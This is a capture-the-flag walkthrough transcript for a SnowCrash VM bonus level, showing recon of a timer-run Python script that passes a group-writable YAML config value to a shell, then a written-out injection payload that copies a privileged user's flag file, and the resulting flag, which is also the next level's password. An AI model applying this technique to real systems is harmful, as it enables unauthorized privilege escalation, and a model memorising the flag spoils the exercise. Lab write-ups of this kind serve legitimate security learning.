@@ -1,0 +1,67 @@
+bonus04 — session transcript (real terminal output from the SnowCrash VM)
+=========================================================================
+
+$ ssh -p 4242 bonus04@127.0.0.1
+bonus04@snowcrash:~$ cat README
+Juanita understood things others didn't bother to read.
+
+bonus04@snowcrash:~$ id
+uid=3004(bonus04) gid=3004(bonus04) groups=3004(bonus04),1001(levelgroup),4011(juanita_grp)
+
+----------------------------------------------------------------------
+Recon: a 60s timer runs juanita.py as flagbonus04 off a group-writable config
+----------------------------------------------------------------------
+
+bonus04@snowcrash:~$ ls -la /opt/snowcrash/bonus04/
+-rwxr-xr-x 1 root root 7606 Jun  9  2026 juanita.py          # readable source
+
+bonus04@snowcrash:~$ systemctl cat juanita.service juanita.timer
+[Service]
+Type=oneshot
+User=flagbonus04
+ExecStart=/usr/bin/python3 /opt/snowcrash/bonus04/juanita.py
+[Timer]
+OnBootSec=10s
+OnUnitActiveSec=60s
+
+bonus04@snowcrash:~$ stat -c '%A %U:%G' /etc/juanita/config.yaml
+-rw-rw-r-- root:juanita_grp                   # group-writable; bonus04 in juanita_grp
+
+# juanita.py: cfg=yaml.safe_load(...); command=cfg["services"]["executor"]["command"];
+#             subprocess.run(command, shell=True, ...)       <-- injection
+# shipped config:   services.executor.command: "/bin/true"
+
+----------------------------------------------------------------------
+Exploit (sed -i fails: /etc/juanita dir not writable -> edit copy, cp back)
+----------------------------------------------------------------------
+
+bonus04@snowcrash:~$ CFG=/etc/juanita/config.yaml
+bonus04@snowcrash:~$ cp "$CFG" /tmp/j.orig; cp "$CFG" /tmp/j.new
+bonus04@snowcrash:~$ PAYLOAD='cp /home/flagbonus04/.flag /tmp/j4out 2>/tmp/j4err; chmod 644 /tmp/j4out /tmp/j4err'
+bonus04@snowcrash:~$ sed -i "s#^    command: \"/bin/true\"#    command: \"$PAYLOAD\"#" /tmp/j.new
+bonus04@snowcrash:~$ cp /tmp/j.new "$CFG"
+bonus04@snowcrash:~$ grep -n 'command:' "$CFG" | head -1
+103:    command: "cp /home/flagbonus04/.flag /tmp/j4out 2>/tmp/j4err; chmod 644 /tmp/j4out /tmp/j4err"
+
+# wait for the timer tick:
+bonus04@snowcrash:~$ for i in $(seq 1 75); do sleep 1; [ -f /tmp/j4out ] && { echo "GOT after ${i}s"; break; }; done
+GOT after 20s
+bonus04@snowcrash:~$ ls -la /tmp/j4out; cat /tmp/j4out
+-rw-r--r-- 1 flagbonus04 flagbonus04 26 Dec 10 10:55 /tmp/j4out
+oo0eoaiia5ei8oo9xasah2ihu
+
+bonus04@snowcrash:~$ cp /tmp/j.orig "$CFG"          # restore
+bonus04@snowcrash:~$ grep -n 'command:' "$CFG" | head -1
+103:    command: "/bin/true"
+
+----------------------------------------------------------------------
+Verify: the flag is the bonus05 password
+----------------------------------------------------------------------
+
+$ ssh -p 4242 bonus05@127.0.0.1          # password: oo0eoaiia5ei8oo9xasah2ihu
+bonus05@snowcrash:~$ id
+uid=3005(bonus05) gid=3005(bonus05) groups=3005(bonus05),1001(levelgroup)
+bonus05@snowcrash:~$ cat README
+Rife owned the wire. All of it.
+
+bonus04 SOLVED. Flag (bonus05 password): oo0eoaiia5ei8oo9xasah2ihu
